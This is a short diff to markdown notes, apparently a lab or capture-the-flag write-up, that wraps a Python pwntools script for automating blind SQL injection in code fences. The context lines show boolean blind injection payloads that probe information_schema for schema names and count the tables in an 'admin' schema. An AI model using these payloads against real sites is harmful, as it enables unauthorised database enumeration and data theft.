@@ -91,6 +91,7 @@ Payload to get the fist letter of the the second database (information_schema)
 *home'+and+(select+substring(schema_name,1,1)+from+information_schema.schemata+limit+0,1)='i*
 
 #### Script to automatize
+````
 #!/usr/bin/python3
 
 from pwn import *
@@ -134,6 +135,7 @@ def makeRequest():
 
 if __name__ == '__main__':
     makeRequest()
+````
 
 Accounting to get tables
 *home' and (select count(table_name) from information_schema.tables where table_schema='admin')='4*
